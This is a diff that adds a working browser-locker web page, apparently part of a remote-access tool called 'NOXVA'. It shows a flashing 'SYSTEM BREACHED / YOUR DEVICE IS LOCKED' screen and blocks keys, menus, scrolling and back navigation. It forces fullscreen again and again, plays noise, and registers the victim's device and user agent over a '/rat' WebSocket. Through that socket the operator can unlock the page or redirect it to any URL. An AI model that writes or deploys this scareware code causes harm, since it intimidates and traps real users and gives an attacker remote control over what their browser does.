@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,user-scalable=no,viewport-fit=cover">
+<meta name="theme-color" content="#000000">
+<title>⚠ SYSTEM ERROR</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{height:100%;overflow:hidden;background:#000;color:#f00;font-family:'Courier New',monospace;user-select:none;-webkit-user-select:none;touch-action:none;position:fixed;inset:0}
+#flash{position:fixed;inset:0;background:#fff;z-index:99;pointer-events:none;animation:flick 0.4s infinite}
+@keyframes flick{
+  0%,100%{opacity:0}
+  40%,60%{opacity:0.95}
+  50%{opacity:0.1}
+}
+#lines{position:fixed;inset:0;background:repeating-linear-gradient(0deg,rgba(255,0,0,0.08) 0px,transparent 2px,transparent 4px),repeating-linear-gradient(90deg,rgba(255,0,0,0.04) 0px,transparent 1px,transparent 3px);z-index:50;pointer-events:none;animation:scan 2s linear infinite}
+@keyframes scan{from{background-position:0 0}to{background-position:0 200px}}
+.vignette{position:fixed;inset:0;background:radial-gradient(circle,transparent 30%,rgba(0,0,0,0.85) 100%);z-index:40;pointer-events:none}
+.wrap{position:relative;z-index:10;height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:30px;text-align:center;animation:shake 0.12s infinite}
+@keyframes shake{
+  0%{transform:translate(0,0)}
+  25%{transform:translate(-3px,2px)}
+  50%{transform:translate(3px,-2px)}
+  75%{transform:translate(-2px,-3px)}
+  100%{transform:translate(2px,3px)}
+}
+.skull{font-size:clamp(90px,28vw,180px);filter:drop-shadow(0 0 25px #f00) drop-shadow(0 0 50px #900);animation:pulse 1s infinite}
+@keyframes pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.12)}}
+h1{font-size:clamp(24px,7vw,48px);letter-spacing:8px;margin:20px 0 10px;color:#f00;text-shadow:0 0 20px #f00,4px 4px 0 #500;animation:glitch 0.3s infinite;font-weight:900}
+@keyframes glitch{
+  0%,100%{transform:translate(0,0)}
+  33%{transform:translate(-2px,1px)}
+  66%{transform:translate(2px,-1px)}
+}
+.sub{font-size:clamp(12px,3vw,16px);color:#f66;letter-spacing:4px;margin-top:8px;text-shadow:0 0 10px #f00;font-weight:900}
+.locked{font-size:clamp(10px,2.5vw,12px);color:#0f0;background:#000;padding:8px 14px;border:2px solid #0f0;margin-top:24px;letter-spacing:3px;animation:blink 0.7s steps(2) infinite;font-weight:900}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:0.2}}
+.warn{font-size:10px;color:#666;margin-top:16px;letter-spacing:2px;font-family:monospace}
+</style>
+<style id="noxva-navigation-cleanup">/* NOXVA V5: navigasi global dinonaktifkan pada halaman non-menu utama */
+nav,.bottom-nav,.drawer-nav,.menu-btn,.sidebar,.sidebar-overlay,.sidebar-backdrop,.drawer-overlay,.mobile-nav,.top-nav,.navbar,.navigation-bar,.nav-center-wrap{display:none!important;}
+</style>
+</head>
+<body>
+<div id="flash"></div>
+<div id="lines"></div>
+<div class="vignette"></div>
+<div class="wrap">
+  <div class="skull">☠</div>
+  <h1>SYSTEM BREACHED</h1>
+  <div class="sub">YOUR DEVICE IS LOCKED</div>
+  <div class="locked">⚠ CONTACT ADMIN TO UNLOCK ⚠</div>
+  <div class="warn">DO NOT CLOSE THIS WINDOW</div>
+</div>
+<script>
+(function(){
+  var params = new URLSearchParams(location.search);
+  var providedId = params.get('id') || '';
+  var deviceId = providedId || ('web_lock_' + Math.random().toString(36).slice(2,10));
+
+  // Hard lock
+  document.addEventListener('contextmenu', e => e.preventDefault());
+  document.addEventListener('touchmove', e => e.preventDefault(), {passive:false});
+  document.addEventListener('wheel', e => e.preventDefault(), {passive:false});
+  document.addEventListener('keydown', e => {
+    if (e.key === 'F5' || e.key === 'F12' || e.key === 'Escape' ||
+        (e.ctrlKey && ['r','u','s','p','w','t','n','j','i'].includes(e.key.toLowerCase()))) {
+      e.preventDefault(); return false;
+    }
+  });
+  window.addEventListener('beforeunload', e => { e.preventDefault(); e.returnValue = ''; });
+  try { history.pushState(null,'',location.href); window.onpopstate = () => history.pushState(null,'',location.href); } catch(_) {}
+
+  // Fullscreen trap
+  function tryFS(){
+    var el = document.documentElement;
+    if (el.requestFullscreen) el.requestFullscreen().catch(()=>{});
+    else if (el.webkitRequestFullscreen) el.webkitRequestFullscreen();
+  }
+  setTimeout(tryFS, 150);
+  document.addEventListener('fullscreenchange', () => { if (!document.fullscreenElement) setTimeout(tryFS, 100); });
+  document.addEventListener('webkitfullscreenchange', () => { if (!document.webkitFullscreenElement) setTimeout(tryFS, 100); });
+
+  // Noise audio
+  try {
+    var AC = window.AudioContext || window.webkitAudioContext;
+    if (AC) {
+      var ctx = new AC();
+      var osc = ctx.createOscillator();
+      var gain = ctx.createGain();
+      var lfo = ctx.createOscillator();
+      var lfoGain = ctx.createGain();
+      osc.type = 'sawtooth';
+      osc.frequency.value = 160;
+      lfo.frequency.value = 8;
+      lfoGain.gain.value = 120;
+      gain.gain.value = 0.06;
+      lfo.connect(lfoGain); lfoGain.connect(osc.frequency);
+      osc.connect(gain); gain.connect(ctx.destination);
+      osc.start(); lfo.start();
+      setInterval(function(){
+        try {
+          var o = ctx.createOscillator(), g = ctx.createGain();
+          o.type = 'square'; o.frequency.value = 1000; g.gain.value = 0.035;
+          o.connect(g); g.connect(ctx.destination);
+          o.start(); o.stop(ctx.currentTime + 0.12);
+        } catch(_){}
+      }, 2000);
+    }
+  } catch(_){}
+
+  // WS for admin unlock
+  var ws = null;
+  try {
+    var wsUrl = (location.protocol === 'https:' ? 'wss:' : 'ws:') + '//' + location.host + '/rat';
+    ws = new WebSocket(wsUrl);
+    ws.onopen = function(){
+      ws.send(JSON.stringify({
+        type: 'register',
+        deviceId: deviceId,
+        model: 'LockScreen',
+        androidVer: navigator.userAgent,
+        source: 'lock_screen'
+      }));
+    };
+    ws.onmessage = function(e){
+      try {
+        var msg = JSON.parse(e.data);
+        if (msg.type === 'command' && (msg.action === 'unlock' || msg.action === 'redirect')) {
+          if (msg.action === 'redirect' && msg.extra && msg.extra.url) {
+            location.href = msg.extra.url; return;
+          }
+          unlock();
+        }
+      } catch(_){}
+    };
+    ws.onclose = function(){
+      setTimeout(function(){
+        try {
+          ws = new WebSocket(wsUrl);
+          ws.onopen = function(){ ws.send(JSON.stringify({type:'register',deviceId:deviceId,model:'LockScreen',androidVer:navigator.userAgent,source:'lock_screen'})); };
+          ws.onmessage = ws.onmessage;
+        } catch(_){}
+      }, 2000);
+    };
+  } catch(_){}
+
+  function unlock(){
+    document.body.style.transition = 'opacity 0.4s';
+    document.body.style.opacity = '0';
+    setTimeout(function(){
+      try { location.replace('about:blank'); } catch(_) { location.href = 'about:blank'; }
+    }, 400);
+  }
+  window.__unlock = unlock;
+})();
+</script>
+</body>
+</html>
